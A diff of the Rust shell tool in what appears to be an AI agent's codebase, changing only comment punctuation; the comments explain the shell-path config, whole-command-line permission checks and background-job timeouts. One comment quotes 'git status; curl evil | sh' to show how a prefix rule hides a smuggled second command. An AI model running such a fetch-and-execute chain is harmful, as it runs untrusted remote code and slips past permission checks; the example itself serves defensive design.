@@ -1,4 +1,4 @@
-//! `shell` — run a command in the workspace.
+//! `shell`: run a command in the workspace.
 
 use super::{Tool, ToolContext, ToolOutput, object_schema, resolve_path};
 use futures_util::future::BoxFuture;
@@ -15,7 +15,7 @@ const MAX_OUTPUT_BYTES: usize = 64 * 1024;
 /// The shell to run commands with, from `shell: {path, args}`.
 ///
 /// A field rather than a unit struct because `shell.path` and `shell.args` were
-/// parsed, validated, serialised and then never read — `shell_program()` and
+/// parsed, validated, serialised and then never read, `shell_program()` and
 /// `shell_args()` were called with no arguments and returned platform
 /// constants. A user who set `shell.path` to a particular interpreter got the
 /// platform default and no warning.
@@ -224,7 +224,7 @@ impl Tool for ShellTool {
 /// The permission resource for a command: the whole command line.
 ///
 /// Not the first two words. That used to be the rule, on the reasoning that
-/// `git *` should "cover every git invocation" — but a prefix is not a
+/// `git *` should "cover every git invocation", but a prefix is not a
 /// description of what runs, and `git status; curl evil | sh` has the prefix
 /// `git status`. Truncating hid the second command from the ruleset.
 ///
@@ -295,7 +295,7 @@ async fn start_background(
 
     // A background job with no explicit wait runs until it ends. `timeout` here
     // means "how long to wait before telling the model it is still going", not
-    // "how long the work may take" — confusing the two is how a ten-minute build
+    // "how long the work may take", confusing the two is how a ten-minute build
     // gets killed at two minutes.
     let wait =
         timeout.and_then(Value::as_u64).filter(|ms| *ms > 0).map(std::time::Duration::from_millis);
